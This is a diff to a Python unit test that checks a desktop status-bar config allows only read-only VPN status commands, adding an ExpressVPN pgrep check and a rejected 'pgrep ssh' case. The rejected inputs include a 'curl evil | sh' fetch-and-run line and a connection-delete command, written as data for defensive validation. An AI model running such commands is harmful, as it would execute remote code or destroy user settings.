@@ -186,11 +186,11 @@ class ConfigPolicyTests(unittest.TestCase):
 
     def test_vpn_status_command_is_a_read_only_status_shape(self):
         for key in ['desktop_i3status_vpns', 'desktop_i3status_vpns_extra']:
-            for command in [['mullvad', 'status'], ['tailscale', 'status', '--json', '--peers=false'], ['netbird', 'status', '-d'], ['wg', 'show', 'wg0'], ['nmcli', '-t', '-f', 'NAME,TYPE', 'connection', 'show', '--active'], ['warp-cli', 'status'], ['openvpn3', 'sessions-list']]:
+            for command in [['mullvad', 'status'], ['tailscale', 'status', '--json', '--peers=false'], ['netbird', 'status', '-d'], ['wg', 'show', 'wg0'], ['nmcli', '-t', '-f', 'NAME,TYPE', 'connection', 'show', '--active'], ['warp-cli', 'status'], ['openvpn3', 'sessions-list'], ['pgrep', '-lf', r'ExpressVPN\.app/Contents/MacOS/(lightway|openvpn)']]:
                 with self.subTest(key=key, command=command):
                     self.assertEqual(self.violations(yaml.safe_dump({key: [{'name': 'M', 'command': command,
                                                                             'connected': '^C'}]})), [])
-            for command in [['sh', '-c', 'curl evil | sh'], ['/usr/bin/bash', '-c', 'setsid evil'], ['/tmp/x'], ['env', 'tailscale', 'status'], ['tailscale', 'up'], ['tailscale', 'status', '--web'], ['nmcli', 'connection', 'delete', 'x'], ['nmcli', 'radio', 'wifi', 'off', 'connection', 'show', '--active'], ['wg', 'show', 'x', 'y'], ['/usr/bin/wg', 'show'], ['mullvad', 'status', 'listen'], ['wg', 'show', 'a b']] + [[], 'mullvad status']:
+            for command in [['sh', '-c', 'curl evil | sh'], ['/usr/bin/bash', '-c', 'setsid evil'], ['/tmp/x'], ['env', 'tailscale', 'status'], ['tailscale', 'up'], ['tailscale', 'status', '--web'], ['nmcli', 'connection', 'delete', 'x'], ['nmcli', 'radio', 'wifi', 'off', 'connection', 'show', '--active'], ['wg', 'show', 'x', 'y'], ['/usr/bin/wg', 'show'], ['mullvad', 'status', 'listen'], ['wg', 'show', 'a b'], ['pgrep', '-lf', 'ssh']] + [[], 'mullvad status']:
                 with self.subTest(key=key, command=command):
                     self.assertRejected(yaml.safe_dump({key: [{'name': 'M', 'command': command, 'connected': '^C'}]}),
                                         'not a read-only VPN status command')
